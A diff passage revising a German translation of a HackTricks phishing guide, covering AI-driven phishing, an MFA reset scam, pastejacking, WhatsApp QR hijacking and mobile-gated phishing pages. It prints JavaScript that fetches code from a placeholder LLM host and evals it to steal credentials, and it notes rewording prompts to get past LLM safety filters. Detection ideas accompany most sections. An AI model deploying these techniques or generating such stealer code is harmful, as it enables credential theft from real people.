+| Ebene | Beispiele für den Einsatz durch Bedrohungsakteure |
 |-------|-----------------------------|
-|Automatisierung|Mehr als 100.000 E-Mails / SMS mit zufälligen Formulierungen und Tracking-Links generieren und versenden.|
-|Generative KI|*Einmalige* E-Mails verfassen, die auf öffentliche M&A-Informationen und Insiderwitze aus sozialen Medien Bezug nehmen; Deepfake-Stimme eines CEOs bei einem Rückrufbetrug einsetzen.|
-|Agentische KI|Selbstständig Domains registrieren, Open-Source-Informationen sammeln und E-Mails für die nächste Phase verfassen, wenn ein Opfer klickt, aber keine Zugangsdaten übermittelt.|
+|Automatisierung|Mehr als 100.000 E-Mails/SMS mit variierter Formulierung und Tracking-Links generieren und versenden.|
+|Generative KI|*Einmalige* E-Mails verfassen, die sich auf öffentliche M&A-Meldungen und Insiderwitze aus sozialen Medien beziehen; die Stimme eines CEO für einen Rückrufbetrug täuschend echt nachahmen.|
+|Agentische KI|Selbstständig Domains registrieren, öffentlich zugängliche Informationen sammeln und Folgemails verfassen, wenn ein Opfer klickt, aber keine Zugangsdaten übermittelt.|
 
 **Abwehr:**  
-• **Dynamische Banner** hinzufügen, die Nachrichten aus nicht vertrauenswürdiger Automatisierung hervorheben (anhand von ARC-/DKIM-Anomalien).  
-• **Sprachbiometrische Challenge-Phrasen** für Telefonanfragen mit hohem Risiko einsetzen.  
+• **Dynamische Banner** hinzufügen, die Nachrichten kennzeichnen, die von nicht vertrauenswürdiger Automatisierung versendet wurden (anhand von ARC-/DKIM-Anomalien).  
+• Für risikoreiche telefonische Anfragen **Challenge-Phrasen für die Stimm-Biometrie** einsetzen.  
 • In Awareness-Programmen kontinuierlich KI-generierte Köder simulieren – statische Vorlagen sind überholt.
 
-Siehe auch – Missbrauch agentischer Browser beim Credential-Phishing:
+Siehe auch – Missbrauch agentischer Browser für Phishing zum Diebstahl von Zugangsdaten:
 
 {{#ref}}
 ai-agent-mode-phishing-abusing-hosted-agent-browsers.md
 {{#endref}}
 
-Siehe auch – Missbrauch lokaler CLI-Tools und MCP durch KI-Agenten (für Inventarisierung von Secrets und Erkennung):
+Siehe auch – Missbrauch lokaler CLI-Tools und MCP durch KI-Agenten (zur Inventarisierung und Erkennung von Geheimnissen):
 
 {{#ref}}
 ai-agent-abuse-local-ai-cli-tools-and-mcp.md
 {{#endref}}
 
-## LLM-gestützte Laufzeitgenerierung von Phishing-JavaScript (Codegenerierung im Browser)
+## <span class="translation-source-anchor" id="llm-assisted-runtime-assembly-of-phishing-javascript-in-browser-codegen"></span>LLM-gestützte Laufzeitgenerierung von Phishing-JavaScript (Codegenerierung im Browser)
 
-Angreifer können harmlos wirkendes HTML bereitstellen und **den Stealer zur Laufzeit generieren**, indem sie eine **vertrauenswürdige LLM-API** um JavaScript bitten und es anschließend im Browser ausführen (z. B. mit `eval` oder einem dynamischen `<script>`).<sup>[[8]](#references)</sup>
+Angreifer können harmlos wirkendes HTML ausliefern und den **Stealer zur Laufzeit generieren** , indem sie eine **vertrauenswürdige LLM-API** um JavaScript bitten und es anschließend im Browser ausführen (z. B. mit `eval` oder dynamischem `<script>`).<sup>[[8]](#references)</sup>
 
-1. **Prompt als Verschleierung:** Exfil-URLs/Base64-Zeichenfolgen im Prompt kodieren; Formulierungen variieren, um Sicherheitsfilter zu umgehen und Halluzinationen zu reduzieren.
-2. **Clientseitiger API-Aufruf:** Beim Laden ruft JavaScript ein öffentliches LLM (Gemini/DeepSeek usw.) oder einen CDN-Proxy auf; im statischen HTML sind nur der Prompt/API-Aufruf enthalten.
-3. **Zusammensetzen und Ausführen:** Die Antwort verketten und ausführen (polymorph bei jedem Besuch):
+1. **Prompt als Verschleierung:** Exfiltrations-URLs/Base64-Zeichenfolgen im Prompt kodieren; die Formulierung iterativ anpassen, um Sicherheitsfilter zu umgehen und Halluzinationen zu verringern.
+2. **Clientseitiger API-Aufruf:** Beim Laden ruft JavaScript ein öffentliches LLM (Gemini/DeepSeek usw.) oder einen CDN-Proxy auf; im statischen HTML sind nur der Prompt und der API-Aufruf enthalten.
+3. **Zusammensetzen und ausführen:** Die Antwort verketten und ausführen (bei jedem Besuch polymorph):
 
 ```javascript
 fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages:[{role:"user",content:promptText}]}),headers:{"Content-Type":"application/json",Authorization:`Bearer ${apiKey}`}})
@@ -624,22 +624,22 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
   .then(j=>{const payload=j.choices?.[0]?.message?.content; eval(payload);});
 ```
 
-4. **Phish/exfil:** Der generierte Code personalisiert den Köder (z. B. durch LogoKit-Token-Parsing) und sendet Zugangsdaten an den im Prompt verborgenen Endpunkt.
+4. **Phishing/Exfiltration:** Generierter Code personalisiert den Köder (z. B. Token-Parsing bei LogoKit) und sendet Zugangsdaten an den im Prompt verborgenen Endpunkt.
 
-**Umgehungsmerkmale**
-- Der Traffic läuft über bekannte LLM-Domains oder seriöse CDN-Proxys, manchmal per WebSockets zu einem Backend.
-- Kein statischer Payload; bösartiges JS existiert erst nach dem Rendern.
-- Nicht-deterministische Generierungen erzeugen pro Sitzung **einzigartige** Stealer.
+**Merkmale der Umgehung**
+- Der Datenverkehr geht an bekannte LLM-Domains oder über seriöse CDN-Proxys, manchmal per WebSockets an ein Backend.
+- Keine statische Payload; schädliches JS existiert erst nach dem Rendern.
+- Nicht deterministische Generierungen erzeugen pro Sitzung **einzigartige** Stealer.
 
-**Erkennungsideen**
-- Sandboxes mit aktiviertem JS ausführen; **runtime `eval` / dynamische Skripterstellung aus LLM-Antworten** kennzeichnen.
-- Nach Frontend-POSTs an LLM-APIs suchen, auf die unmittelbar `eval`/`Function` mit dem zurückgegebenen Text folgt.
-- Bei nicht genehmigten LLM-Domains im Client-Traffic mit anschließenden Zugangsdaten-POSTs Alarm auslösen.
+**Ideen zur Erkennung**
+- Sandboxes mit aktiviertem JS ausführen; **zur Laufzeit ausgeführtes `eval`/dynamische Skripterstellung aus Antworten von LLMs** erkennen.
+- Nach ausgehenden POSTs von Frontends an LLM-APIs suchen, auf die unmittelbar ein `eval`/`Function` mit dem zurückgegebenen Text folgt.
+- Bei nicht genehmigten LLM-Domains im Client-Datenverkehr sowie anschließenden POSTs mit Zugangsdaten alarmieren.
 
 ---
 
-## MFA Fatigue / Push Bombing Variante – Erzwungener Reset
-Zusätzlich zu klassischem Push-Bombing erzwingen Angreifer während des Helpdesk-Anrufs einfach **eine neue MFA-Registrierung** und machen so das bestehende Token des Benutzers ungültig. Jede anschließende Login-Aufforderung wirkt für das Opfer legitim.
+## <span class="translation-source-anchor" id="mfa-fatigue--push-bombing-variant--forced-reset"></span>MFA-Müdigkeit / Push-Bombing-Variante – erzwungene Zurücksetzung
+Neben klassischem Push-Bombing **erzwingen die Angreifer einfach eine neue MFA-Registrierung** während des Helpdesk-Anrufs und setzen damit das bestehende Token des Benutzers außer Kraft. Jede nachfolgende Anmeldeaufforderung wirkt für das Opfer legitim.
 
 ```text
 [Attacker]  →  Help-Desk:  “I lost my phone while travelling, can you unenrol it so I can add a new authenticator?”
@@ -647,32 +647,32 @@ Zusätzlich zu klassischem Push-Bombing erzwingen Angreifer während des Helpdes
 [Attacker]  →  Completes new TOTP enrolment on their own device
 ```
 
-Überwache AzureAD/AWS/Okta-Ereignisse, bei denen **`deleteMFA` + `addMFA`** innerhalb weniger Minuten von derselben IP aus auftreten.
+AzureAD-/AWS-/Okta-Ereignisse überwachen, bei denen **`deleteMFA` + `addMFA`** **innerhalb weniger Minuten von derselben IP-Adresse aus** auftreten.
 
 
 
-## Clipboard Hijacking / Pastejacking
+## Clipboard-Hijacking / Pastejacking
 
-Angreifer können über eine kompromittierte oder typosquattete Webseite unbemerkt schädliche Befehle in die Zwischenablage des Opfers kopieren und den Benutzer dann dazu bringen, sie in **Win + R**, **Win + X** oder ein Terminalfenster einzufügen. So wird beliebiger Code ohne Download oder Anhang ausgeführt.
+Angreifer können von einer kompromittierten oder per Typosquatting nachgeahmten Webseite unbemerkt schädliche Befehle in die Zwischenablage des Opfers kopieren und es dann dazu bringen, sie in **Win + R**, **Win + X** oder ein Terminalfenster einzufügen. So wird beliebiger Code ohne Download oder Anhang ausgeführt.
 
 
 {{#ref}}
 clipboard-hijacking.md
 {{#endref}}
 
-## Mobile Phishing & Verteilung bösartiger Apps (Android & iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>Mobiles Phishing und Verbreitung schädlicher Apps (Android und iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### WhatsApp-Geräteverknüpfung kapern durch QR-Social-Engineering
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>Übernahme der WhatsApp-Geräteverknüpfung durch QR-Code-Social-Engineering
 * Eine Köderseite (z. B. ein gefälschter „Kanal“ eines Ministeriums/CERT) zeigt einen WhatsApp-Web-/Desktop-QR-Code an und weist das Opfer an, ihn zu scannen. Dadurch wird der Angreifer unbemerkt als **verknüpftes Gerät** hinzugefügt.<sup>[[12]](#references)</sup>
-* Der Angreifer erhält sofort Einblick in Chats und Kontakte, bis die Sitzung entfernt wird. Opfer sehen später möglicherweise eine Benachrichtigung über ein „neues verknüpftes Gerät“; Verteidiger können nach unerwarteten Geräteverknüpfungsereignissen suchen, die kurz nach Besuchen nicht vertrauenswürdiger QR-Seiten auftreten.
+* Der Angreifer erhält sofort Einblick in Chats und Kontakte, bis die Sitzung beendet wird. Opfer sehen möglicherweise später eine Benachrichtigung über ein „neues verknüpftes Gerät“; Verteidiger können kurz nach Besuchen nicht vertrauenswürdiger QR-Code-Seiten nach unerwarteten Geräteverknüpfungsereignissen suchen.
 
-### Durch Mobilgeräteprüfung abgeschirmtes Phishing zur Umgehung von Crawlern/Sandboxes
-Operatoren schalten zunehmend eine einfache Geräteprüfung vor ihre Phishing-Abläufe, damit Desktop-Crawler die endgültigen Seiten nicht erreichen. Ein gängiges Muster ist ein kleines Skript, das prüft, ob das DOM Touch-Eingaben unterstützt, und das Ergebnis an einen Server-Endpunkt sendet. Nicht-mobile Clients erhalten HTTP 500 (oder eine leere Seite), während mobilen Benutzern der vollständige Ablauf angezeigt wird.<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>Auf Mobilgeräte beschränktes Phishing zur Umgehung von Crawlern und Sandboxes
+Angreifer schalten ihre Phishing-Abläufe zunehmend hinter einer einfachen Geräteprüfung, sodass Desktop-Crawler die endgültigen Seiten nie erreichen. Ein gängiges Muster ist ein kleines Skript, das prüft, ob das DOM Touch-Eingaben unterstützt, und das Ergebnis an einen Server-Endpunkt sendet. Nicht mobile Clients erhalten HTTP 500 (oder eine leere Seite), während mobile Benutzer den vollständigen Ablauf angezeigt bekommen.<sup>[[7]](#references)</sup>
 
 Minimales Client-Snippet (typische Logik):
 
@@ -680,7 +680,7 @@ Minimales Client-Snippet (typische Logik):
 <script src="/static/detect_device.js"></script>
 ```
 
-`detect_device.js`-Logik (vereinfacht):
+Logik von `detect_device.js` (vereinfacht):
 
 ```javascript
 const isMobile = ('ontouchstart' in document.documentElement);
@@ -688,35 +688,35 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
   .then(()=>location.reload());
 ```
 
-Serververhalten, das häufig beobachtet wird:
-- Setzt beim ersten Laden ein Session-Cookie.
+Häufig beobachtetes Serververhalten:
+- Setzt beim ersten Laden ein Sitzungscookie.
 - Akzeptiert `POST /detect {"is_mobile":true|false}`.
-- Gibt bei nachfolgenden GETs `500` (oder einen Platzhalter) zurück, wenn `is_mobile=false`; liefert Phishing-Inhalte nur, wenn `true`.
+- Liefert bei nachfolgenden GET-Anfragen `is_mobile=false` den Statuscode 500 (oder einen Platzhalter); Phishing-Inhalte werden nur bei `true` ausgeliefert.
 
-Heuristiken zur Suche und Erkennung:
+Heuristiken für Threat Hunting und Erkennung:
 - urlscan-Abfrage: `filename:"detect_device.js" AND page.status:500`
-- Web-Telemetrie: Abfolge von `GET /static/detect_device.js` → `POST /detect` → HTTP 500 bei nicht mobilen Geräten; legitime Pfade mobiler Opfer liefern 200 mit anschließendem HTML/JS.
-- Seiten blockieren oder genauer prüfen, wenn Inhalte ausschließlich anhand von `ontouchstart` oder ähnlichen Geräteprüfungen angezeigt werden.
+- Webtelemetrie: Abfolge von `GET /static/detect_device.js` → `POST /detect` → HTTP 500 bei Nicht-Mobilgeräten; legitime Pfade für mobile Opfer liefern 200 mit anschließendem HTML/JS.
+- Seiten blockieren oder genauer prüfen, wenn sie Inhalte ausschließlich anhand von `ontouchstart` oder ähnlichen Geräteprüfungen anzeigen.
 
-Verteidigungstipps:
-- Crawler mit mobilähnlichen Fingerprints und aktiviertem JS ausführen, um geschützte Inhalte sichtbar zu machen.
-- Bei verdächtigen 500-Antworten nach `POST /detect` auf neu registrierten Domains einen Alarm auslösen.
+Schutzmaßnahmen:
+- Crawler mit mobilgeräteähnlichen Fingerprints und aktiviertem JS ausführen, um gesperrte Inhalte aufzudecken.
+- Bei verdächtigen 500-Antworten nach `POST /detect` auf neu registrierten Domains Alarm auslösen.
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
-- [1] [Generieren von Domain-Varianten für Phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
-- [2] [Phishing finden: Tools und Techniken (0xPatrik)](https://0xpatrik.com/phishing-domains/)
-- [3] [Zugangsdaten stehlen und 2FA mit noVNC umgehen (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
+- [1] [Generieren von Domainvarianten für Phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [2] [Phishing aufspüren: Tools und Techniken (0xPatrik)](https://0xpatrik.com/phishing-domains/)
+- [3] [Anmeldedaten stehlen und 2FA mit noVNC umgehen (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
 - [4] [Sitzungen stehlen und 2FA mit EvilnoVNC umgehen (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
 - [5] [DKIM mit Postfix unter Debian Wheezy installieren und konfigurieren (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [Globaler Incident-Response-Bericht 2025 von Unit 42 – Ausgabe Social Engineering](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Silent Smishing – mobilbeschränkte Phishing-Infrastruktur und Heuristiken (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [Die nächste Grenze von Runtime-Assembly-Angriffen: LLMs zur Echtzeitgenerierung von Phishing-JavaScript einsetzen](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Identitätsdiebstahl, Click Hijacking und TDS: Einblicke in ein Ökosystem zur Malware-Verbreitung](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
-- [10] [Bitsquatting von Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Datenverkehr zu Microsofts windows.com durch Bit-Flipping umleiten (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
-- [12] [Liebe? In Wirklichkeit: Gefälschte Dating-App als Köder in gezielter Spyware-Kampagne in Pakistan eingesetzt](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
-- [13] [ESET GhostChat IoCs und Samples](https://github.com/eset/malware-ioc/tree/master/ghostchat)
+- [6] [Globaler Incident-Response-Bericht 2025 von Unit 42 – Ausgabe zu Social Engineering](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [Silent Smishing – mobile-geschützte Phishing-Infrastruktur und Heuristiken (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [Die nächste Grenze bei Runtime-Assembly-Angriffen: LLMs zur Generierung von Phishing-JavaScript in Echtzeit nutzen](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [Identitätsvortäuschung, Click Hijacking und TDS: Einblicke in ein Ökosystem zur Verbreitung von Malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [10] [Bitsquatting auf Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
+- [11] [Umleitung des Datenverkehrs von Microsofts windows.com durch Bitflipping (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [12] [Liebe? Eher nicht: Gefälschte Dating-App als Köder in gezielter Spyware-Kampagne in Pakistan eingesetzt](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
+- [13] [ESET GhostChat: IoCs und Samples](https://github.com/eset/malware-ioc/tree/master/ghostchat)
 - [14] [AdFection aufgedeckt: Wie Discover-Tech gezielte Werbung in eine Pipeline für Zero-Click-Söldner-Spyware verwandelte](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
